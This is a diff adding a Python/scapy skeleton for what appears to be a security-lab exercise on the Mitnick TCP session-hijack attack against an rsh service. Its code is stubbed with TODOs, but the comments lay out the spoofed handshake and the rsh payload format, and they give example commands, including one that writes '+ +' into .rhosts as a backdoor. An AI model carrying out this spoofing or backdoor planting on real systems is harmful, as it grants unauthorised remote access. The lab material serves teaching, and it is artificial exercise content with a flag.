@@ -1,0 +1,83 @@
+#!/usr/bin/env python3
+"""
+Mitnick Attack - session hijack skeleton
+-----------------------------------------
+Fill in the TODOs. Run as root (sudo python3 hijack_skeleton.py).
+
+Network facts for THIS sandbox (do not change):
+  X_TERMINAL      = "10.9.0.5"   # the victim, runs rshd on port 514
+  TRUSTED_SERVER  = "10.9.0.6"   # the host you are impersonating
+  RSH_PORT        = 514
+  CLIENT_SRC_PORT = 1023          # source port a real rsh client uses
+  STDERR_PORT     = <see your_port.txt in this directory>  # unique per sandbox
+
+You may only read the sequence number, flags and length fields out of
+sniffed packets, exactly like in the lab sheet - no blind ISN prediction.
+"""
+from scapy.all import IP, TCP, sr1, send, sniff, Raw
+import sys
+
+X_TERMINAL = "10.9.0.5"
+TRUSTED_SERVER = "10.9.0.6"
+RSH_PORT = 514
+CLIENT_SRC_PORT = 1023
+
+# TODO 1: set this to the port number in your_port.txt (same directory).
+STDERR_PORT = 0  # <-- replace 0 with your assigned port
+
+
+def step1_spoof_syn():
+    """Send a spoofed SYN as if it came from TRUSTED_SERVER:CLIENT_SRC_PORT."""
+    ip = IP(src=TRUSTED_SERVER, dst=X_TERMINAL)
+    syn = TCP(sport=CLIENT_SRC_PORT, dport=RSH_PORT, flags="S", seq=1000)
+    # TODO 2: send `ip/syn` on the wire (not via sr1, since the real reply
+    # will come back to TRUSTED_SERVER, not to us - sniff for it instead).
+    raise NotImplementedError
+
+
+def step2_sniff_synack():
+    """Sniff for the SYN-ACK that X_TERMINAL sends back to TRUSTED_SERVER.
+
+    TODO 3: use scapy.sniff(filter=..., count=1, timeout=...) with a BPF
+    filter that matches only this handshake, then return pkt[TCP].seq.
+    """
+    raise NotImplementedError
+
+
+def step3_spoof_ack_and_data(server_isn, command):
+    """Complete the handshake and push the rsh payload.
+
+    rsh wire format (null-byte separated, exactly 4 fields):
+        "<stderr-port>\\x00<local-user>\\x00<remote-user>\\x00<command>\\x00"
+
+    TODO 4: build the ACK (ack=server_isn+1) and send it.
+    TODO 5: build the data packet with the rsh payload above, using
+            STDERR_PORT, "seed", "seed", and `command`. Send it with the
+            correct seq (client ISN + 1) and ack (server_isn + 1).
+    """
+    raise NotImplementedError
+
+
+def step4_complete_stderr_connection():
+    """Answer X_TERMINAL's second (stderr) connection attempt to
+    TRUSTED_SERVER:STDERR_PORT with a spoofed SYN-ACK so the handshake
+    completes and the command actually runs.
+
+    TODO 6: sniff for the SYN to port STDERR_PORT, then spoof a SYN-ACK
+    back, acking it correctly.
+    """
+    raise NotImplementedError
+
+
+if __name__ == "__main__":
+    # TODO 7: call the steps above in order, first with a command that
+    # proves arbitrary code execution, e.g.
+    #   command = 'id > /tmp/hijack_proof.txt'
+    # (the real flag value is NOT shown here - you will read it back later,
+    # through the backdoor you create in the next step, once that same
+    # command chain has copied it where you can reach it)
+    # then again with
+    #   command = 'echo "+ +" > .rhosts'
+    # to make the access permanent.
+    print("Fill in the TODOs first.")
+    sys.exit(1)
